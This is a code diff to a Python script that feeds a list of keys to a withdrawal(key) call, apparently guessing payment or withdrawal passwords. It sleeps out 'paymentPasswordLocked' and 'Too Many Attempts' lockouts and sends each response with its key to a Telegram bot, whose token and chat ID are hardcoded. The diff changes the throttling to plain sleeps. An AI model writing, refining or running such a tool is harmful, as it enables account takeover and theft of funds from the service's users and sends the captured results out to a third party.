@@ -15,13 +15,6 @@ def getKeysFile(filename):
     except Exception as e:
         raise(e)
 
-def checkTime(startTime, limit):
-    nowTime = time.time()
-    total = nowTime - startTime
-    if total >= limit: return True
-    return False
-
-
 def telegram(result:str):
     TOKEN = "9132282870:AAFz--gpUm2xp3DadDq1Liw_nBHbh83TiE8"
     CHAT_ID = "7392182547"
@@ -76,30 +69,27 @@ def addKey(key, keys: set):
     if keys is None: keys = {key}
     else: keys.add(key)
 
-def run(key, keys, req: list):
+def run(key, keys):
     if isNotExistKey(key, keys):
         msg = withdrawal(key)
-        req[1] = time.time()
         err = ("auth.errors.paymentPasswordLocked", "Too Many Attempts.")
-        if msg == err[0] or msg == err[1]: 
-            req[0] = 5 * 60
+        if msg == err[0] or msg == err[1]:
+            time.sleep(300)
             return True
         else:
-            req[0] = 0
             addKey(key, keys)
             telegram(f"{msg} {key}")
+            time.sleep(2)
             return False
 
 keys = set()
-req = [0, time.time()] #[limit, startTime]
 
 if len(sys.argv) == 2:
     try:
         keysfile = getKeysFile(sys.argv[1])
         i = 0
         while(i < len(keysfile)):
-            if checkTime(req[1], req[0]):
-                lock = run(keysfile[i], keys, req)
-                if not lock: i += 1
+            lock = run(keysfile[i], keys)
+            if not lock: i += 1
     except Exception as e:
         print(e)
